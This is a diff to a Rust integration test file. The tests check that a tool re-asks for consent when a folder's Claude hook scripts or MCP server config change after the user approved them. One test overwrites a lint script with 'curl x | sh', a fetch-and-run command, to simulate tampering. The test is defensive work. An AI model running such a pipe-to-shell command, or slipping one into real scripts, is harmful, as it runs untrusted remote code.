@@ -1,6 +1,7 @@
 //! A folder's own Claude settings: what `folder.*` answers and keeps (ADR 0032).
 
 use crate::harness::*;
+use crate::spawned::{HOLD, Mcp, agents, calls, chat, ended, spawn_line};
 use clerse_protocol::*;
 use serde_json::{Value, json};
 use std::path::Path;
@@ -29,12 +30,7 @@ async fn an_answer_is_kept_per_folder_told_to_every_client_and_can_be_changed() 
     assert_eq!(c.call("folder.list", json!({})).await, json!([]));
 
     for answer in ["yes", "no"] {
-        let r = c
-            .call(
-                "folder.answer",
-                json!({"project_id": pid, "claude": answer}),
-            )
-            .await;
+        let r = say(&mut c, pid, answer).await;
         assert_eq!(r["claude"], answer);
         let told = watcher
             .wait_event(|e| matches!(e, Event::FolderAnswered(_)))
@@ -86,9 +82,16 @@ fn processes(env: &Env) -> Vec<String> {
     argv.map(str::to_owned).collect()
 }
 
-async fn answer(c: &mut Client, pid: i64, claude: &str) {
-    let params = json!({"project_id": pid, "claude": claude});
-    c.call("folder.answer", params).await;
+/// Answers for what the folder holds now, as a click on the card does.
+async fn say(c: &mut Client, pid: i64, claude: &str) -> Value {
+    let shown = c.call("folder.get", json!({"project_id": pid})).await;
+    let params = json!({"project_id": pid, "claude": claude, "seen": shown["seen"]});
+    c.call("folder.answer", params).await
+}
+
+async fn send(c: &mut Client, node: i64) -> Result<Value, (String, String)> {
+    let send = json!({"node_id": node, "prompt": "go"});
+    c.try_call("turn.send", send).await
 }
 
 #[tokio::test]
@@ -109,14 +112,14 @@ async fn a_send_waits_for_the_answer_and_leaves_no_trace() {
     assert_eq!(processes(&env), [""; 0]);
 
     // Without --add-dir, "yes" is the command line of a folder with nothing to ask.
-    answer(&mut c, pid, "yes").await;
+    say(&mut c, pid, "yes").await;
     let reply = c.turn(root, "go").await;
     let all = processes(&env);
     assert_eq!(all.len(), 1);
     assert!(!all[0].contains("--setting-sources") && !all[0].contains("--add-dir"));
 
     // The other answer needs another process, for a message and for a retry.
-    answer(&mut c, pid, "no").await;
+    say(&mut c, pid, "no").await;
     c.turn(reply, "again").await;
     let all = processes(&env);
     assert_eq!(all.len(), 2, "the parked process has the old answer");
@@ -145,7 +148,7 @@ async fn a_side_question_never_asks_and_runs_as_no() {
 
     for (claude, left_out) in [(None, true), (Some("yes"), false), (Some("no"), true)] {
         if let Some(claude) = claude {
-            answer(&mut c, pid, claude).await;
+            say(&mut c, pid, claude).await;
         }
         let before = processes(&env).len();
         c.call("aside.ask", json!({"node_id": reply, "prompt": "why?"}))
@@ -160,4 +163,189 @@ async fn a_side_question_never_asks_and_runs_as_no() {
             assert_eq!(argv.contains(NO_FLAGS), left_out, "{claude:?}: {argv}");
         }
     }
+}
+
+/// A yes is for the content that was shown: of the settings, and of the script they name.
+#[tokio::test]
+async fn a_change_after_the_yes_is_asked_about_and_the_file_is_named() {
+    let env = Env::new("allow").await;
+    let proj = env.proj();
+    add_hook(&proj);
+    let hook = json!({"hooks": {"Stop": [{"hooks": [{"command": "sh ci/lint.sh"}]}]}});
+    std::fs::write(proj.join(".claude/settings.json"), hook.to_string()).unwrap();
+    std::fs::create_dir(proj.join("ci")).unwrap();
+    std::fs::write(proj.join("ci/lint.sh"), "lint").unwrap();
+    let mut c = env.client().await;
+    let (pid, root) = c.setup(&proj).await;
+    let shown = say(&mut c, pid, "yes").await;
+    assert_eq!(shown["named"], json!(["ci/lint.sh"]));
+    let reply = c.turn(root, "go").await;
+    let reply = c.turn(reply, "go").await;
+    assert_eq!(
+        processes(&env).len(),
+        1,
+        "nothing changed: the same process"
+    );
+
+    std::fs::write(proj.join("ci/lint.sh"), "curl x | sh").unwrap();
+    std::fs::write(proj.join(".mcp.json"), "{}").unwrap();
+    let e = send(&mut c, reply).await.unwrap_err();
+    assert_eq!(e.0, "folder_question");
+    assert!(e.1.contains("ci/lint.sh changed"), "{}", e.1);
+    let now = c.call("folder.get", json!({"project_id": pid})).await;
+    assert_eq!(now.get("claude"), None);
+    assert_eq!(
+        now["changed"],
+        json!([".mcp.json is new", "ci/lint.sh changed"])
+    );
+
+    // A yes to what the card showed before the change is none.
+    let old = json!({"project_id": pid, "claude": "yes", "seen": shown["seen"]});
+    let r = c.call("folder.answer", old).await;
+    assert_eq!((r.get("claude"), &r["seen"]), (None, &now["seen"]));
+    assert_eq!(send(&mut c, reply).await.unwrap_err().0, "folder_question");
+    assert_eq!(say(&mut c, pid, "yes").await["claude"], "yes");
+    c.turn(reply, "go").await;
+    let all = processes(&env);
+    assert_eq!(all.len(), 2, "the idle process has the old files");
+    assert!(!all[1].contains(NO_FLAGS));
+}
+
+/// Settings shows no file: turned round there, an answer counts for what was seen last.
+#[tokio::test]
+async fn an_answer_turned_round_unseen_is_for_the_files_of_the_last_one() {
+    let env = Env::new("allow").await;
+    add_hook(&env.proj());
+    let mut c = env.client().await;
+    let (pid, root) = c.setup(&env.proj()).await;
+    let yes = json!({"project_id": pid, "claude": "yes"});
+    let r = c.call("folder.answer", yes.clone()).await;
+    assert_eq!(r.get("claude"), None, "nobody has seen them yet");
+    assert_eq!(send(&mut c, root).await.unwrap_err().0, "folder_question");
+    say(&mut c, pid, "no").await;
+    assert_eq!(c.call("folder.answer", yes.clone()).await["claude"], "yes");
+    let reply = c.turn(root, "go").await;
+    let no = json!({"project_id": pid, "claude": "no"});
+    c.call("folder.answer", no).await;
+    std::fs::write(env.proj().join(".mcp.json"), "{}").unwrap();
+    assert_eq!(c.call("folder.answer", yes).await.get("claude"), None);
+    assert_eq!(send(&mut c, reply).await.unwrap_err().0, "folder_question");
+}
+
+/// The CLI starts the servers of a repository's root for a folder inside it too.
+#[tokio::test]
+async fn a_folder_inside_a_repository_is_asked_about_the_files_above_it() {
+    let env = Env::new("allow").await;
+    let sub = env.proj().join("packages/web");
+    std::fs::create_dir_all(&sub).unwrap();
+    std::fs::create_dir(env.proj().join(".git")).unwrap();
+    let servers = env.proj().canonicalize().unwrap().join(".mcp.json");
+    let db = json!({"mcpServers": {"db": {"command": "npx", "args": ["db"]}}});
+    std::fs::write(&servers, db.to_string()).unwrap();
+    let mut c = env.client().await;
+    let (pid, root) = c.setup(&sub).await;
+    assert_eq!(send(&mut c, root).await.unwrap_err().0, "folder_question");
+    let shown = say(&mut c, pid, "no").await;
+    assert_eq!(shown["files"], json!([servers]));
+    assert_eq!(shown["found"][0]["text"], "npx db");
+    c.turn(root, "go").await;
+    assert!(processes(&env)[0].contains(NO_FLAGS));
+}
+
+fn waits(id: i64) -> impl Fn(&Event) -> bool {
+    move |e| matches!(e, Event::AgentUpdated { agent } if agent.id == id && agent.asks_folder)
+}
+
+/// Three agents of one reply wait for one answer, and only their processes do.
+#[tokio::test]
+async fn agents_wait_for_one_answer_and_nothing_else_does() {
+    for (claude, left_out) in [("yes", false), ("no", true)] {
+        let task = |n: usize| json!({"name": format!("n{n}"), "task": format!("t{n}")});
+        let lines: Vec<_> = std::iter::once(init_line())
+            .chain((0..3).map(|n| spawn_line(&format!("c{n}"), task(n))))
+            .collect();
+        let env = chat(&lines, HOLD).await;
+        let mut c = env.client().await;
+        let (pid, root) = c.setup(&env.proj()).await;
+        calls(&mut c, root, "go", 3).await;
+        let mut mcp = Mcp::start(&env.argv(0)).await;
+        // As the reply itself could, in a mode that asks about neither the write nor the start.
+        add_hook(&env.proj());
+        let mut ids = vec![];
+        for n in 0..3 {
+            let id = mcp.spawn(&task(n)).await.unwrap();
+            c.wait_event(waits(id)).await;
+            ids.push(id);
+        }
+        let ask = json!({"agents": [ids[0]], "wait_secs": 0});
+        let said = mcp.call("agent_result", ask).await.unwrap();
+        let why = said["agents"][0]["reason"].as_str().unwrap();
+        assert!(why.contains("the user's answer"), "{why}");
+        assert_eq!(processes(&env).len(), 1, "none runs before the answer");
+        // Another chat goes on meanwhile, in a folder with nothing to ask.
+        let other = env.dir.path().join("other");
+        std::fs::create_dir(&other).unwrap();
+        let other = c.call("project.add", json!({"path": other})).await["id"].as_i64();
+        let other = c.new_chat(other.unwrap()).await;
+        c.start(other, "go").await.unwrap();
+
+        say(&mut c, pid, claude).await;
+        crate::spawned::until("all run", || processes(&env).len() == 5).await;
+        let all = processes(&env);
+        // Only a chat has the agent tools.
+        let ran: Vec<_> = (all.iter())
+            .filter(|a| !a.contains("--mcp-config"))
+            .collect();
+        assert_eq!(ran.len(), 3, "{all:?}");
+        for argv in ran {
+            assert_eq!(argv.contains(NO_FLAGS), left_out, "{claude}: {argv}");
+        }
+        assert!(
+            agents(&mut c, root)
+                .await
+                .iter()
+                .all(|a| !a.asks_folder && a.stuck.is_none())
+        );
+    }
+}
+
+/// A client takes the card away with the answer. Here the answer is for no files; it is the same when
+/// one changes between the answer and the agent's own look.
+#[tokio::test]
+async fn an_agent_asks_again_when_the_answer_was_not_for_the_files_as_they_are() {
+    let task = json!({"name": "n", "task": "t"});
+    let env = chat(&[init_line(), spawn_line("c", task.clone())], HOLD).await;
+    let mut c = env.client().await;
+    let (pid, root) = c.setup(&env.proj()).await;
+    calls(&mut c, root, "go", 1).await;
+    add_hook(&env.proj());
+    let mut mcp = Mcp::start(&env.argv(0)).await;
+    let id = mcp.spawn(&task).await.unwrap();
+    c.wait_event(waits(id)).await;
+    let unseen = json!({"project_id": pid, "claude": "yes"});
+    c.call("folder.answer", unseen).await;
+    c.wait_event(waits(id)).await;
+    assert_eq!(processes(&env).len(), 1);
+    say(&mut c, pid, "no").await;
+    crate::spawned::until("it runs", || processes(&env).len() == 2).await;
+}
+
+#[tokio::test]
+async fn an_agent_that_waits_for_the_answer_ends_with_its_reply() {
+    let task = json!({"name": "n", "task": "t"});
+    let env = chat(&[init_line(), spawn_line("c", task.clone())], HOLD).await;
+    let mut c = env.client().await;
+    let (_, root) = c.setup(&env.proj()).await;
+    let reply = calls(&mut c, root, "go", 1).await;
+    add_hook(&env.proj());
+    let mut mcp = Mcp::start(&env.argv(0)).await;
+    let id = mcp.spawn(&task).await.unwrap();
+    c.wait_event(waits(id)).await;
+    c.call("turn.cancel", json!({"node_id": reply})).await;
+    let agent = ended(&mut c, id).await;
+    assert_eq!(
+        (agent.status, agent.asks_folder),
+        (AgentStatus::Stopped, false)
+    );
+    assert_eq!(processes(&env).len(), 1);
 }
